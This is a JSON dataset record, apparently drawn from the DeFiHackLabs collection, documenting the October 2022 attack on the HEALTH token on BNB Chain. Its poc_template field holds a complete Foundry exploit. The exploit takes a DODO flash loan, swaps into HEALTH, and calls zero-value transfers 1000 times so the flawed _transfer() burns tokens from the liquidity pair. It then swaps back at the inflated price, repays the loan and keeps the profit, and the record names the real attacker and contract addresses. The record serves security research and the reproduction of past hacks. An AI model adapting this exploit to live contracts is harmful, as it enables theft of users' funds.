@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20221001_health",
+  "slug": "health_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "HEALTH",
+  "attack_date": "2022-10-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x32B166e082993Af6598a89397E82e123ca44e74E#code#L799",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~16.64 BNB\n// Attacker : 0xDE78112FF006f166E4ccfe1dfE4181C9619D3b5D\n// Attack Contract : 0x80e5FC0d72e4814cb52C16A18c2F2B87eF1Ea2d4\n// Vulnerable Contract : 0x32B166e082993Af6598a89397E82e123ca44e74E\n// Attack Tx : https://bscscan.com/tx/0xae8ca9dc8258ae32899fe641985739c3fa53ab1f603973ac74b424e165c66ccf\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x32B166e082993Af6598a89397E82e123ca44e74E#code#L799\n\n// @Analysis\n// Twitter BlockSecTeam : https://twitter.com/BlockSecTeam/status/1583073442433495040\n\ncontract ContractTest is Test {\n    IERC20 constant HEALTH_TOKEN = IERC20(0x32B166e082993Af6598a89397E82e123ca44e74E);\n    IWBNB constant WBNB_TOKEN = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    Uni_Pair_V2 constant WBNB_HEALTH_PAIR = Uni_Pair_V2(0xF375709DbdE84D800642168c2e8bA751368e8D32);\n    Uni_Router_V2 constant PS_ROUTER = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    address constant DODO_DVM = 0x0fe261aeE0d1C4DFdDee4102E82Dd425999065F4;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 22_337_425);\n        // Adding labels to improve stack traces' readability\n        vm.label(address(WBNB_TOKEN), \"WBNB\");\n        vm.label(address(HEALTH_TOKEN), \"HEALTH\");\n        vm.label(address(WBNB_HEALTH_PAIR), \"WBNB_HEALTH_PAIR\");\n        vm.label(address(PS_ROUTER), \"PS_ROUTER\");\n        vm.label(DODO_DVM, \"DODO_DVM\");\n        vm.label(0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56, \"BUSD\");\n        vm.label(0x64d868F307263f8566172fc42D75Ea03A5690271, \"HEALTH_DEV_ADDRESS\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"[Start] Attacker WBNB balance before exploit\", WBNB_TOKEN.balanceOf(address(this)), 18\n        );\n\n        // Approving PancakeSwap router to spend attacker's WBNB and HEALTH\n        WBNB_TOKEN.approve(address(PS_ROUTER), type(uint256).max);\n        HEALTH_TOKEN.approve(address(PS_ROUTER), type(uint256).max);\n\n        // Requesting 40 WBNB via flashloan from DODO DVM. Payload is in the callback (DPPFlashLoanCall).\n        DVM(DODO_DVM).flashLoan(40 * 1e18, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\n            \"[End] Attacker WBNB balance after exploit\", WBNB_TOKEN.balanceOf(address(this)), 18\n        );\n    }\n\n    /*\n     * Callback function called by DODO DVM during the flashloan\n     */\n    function DPPFlashLoanCall(\n        address, /*sender*/\n        uint256, /*baseAmount*/\n        uint256, /*quoteAmount*/\n        bytes calldata /*data*/\n    ) external {\n        // Swap all WBNB to HEALTH\n        _WBNBToHEALTH();\n\n        // Actual payload exploiting the vulnerability in `_transfer()` function\n        // This will make the `_transfer()` function burn a lot of HEALTH tokens\n        // from the pair, so increase its price in relation to WBNB\n        for (uint256 i = 0; i < 1000; i++) {\n            HEALTH_TOKEN.transfer(address(this), 0);\n        }\n\n        // Swap all HEALTH to WBNB to repay the flashloan and keep the profit\n        _HEALTHToWBNB();\n\n        // Returning only the 40 flashloaned WBNB\n        WBNB_TOKEN.transfer(DODO_DVM, 40 * 1e18);\n    }\n\n    /**\n     * Auxiliary function to swap all WBNB to HEALTH\n     */\n    function _WBNBToHEALTH() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB_TOKEN);\n        path[1] = address(HEALTH_TOKEN);\n        PS_ROUTER.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB_TOKEN.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    /**\n     * Auxiliary function to swap all HEALTH to WBNB\n     */\n    function _HEALTHToWBNB() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(HEALTH_TOKEN);\n        path[1] = address(WBNB_TOKEN);\n        PS_ROUTER.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            HEALTH_TOKEN.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-10/HEALTH_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/BlockSecTeam/status/1583073442433495040"
+    ]
+  }
+}
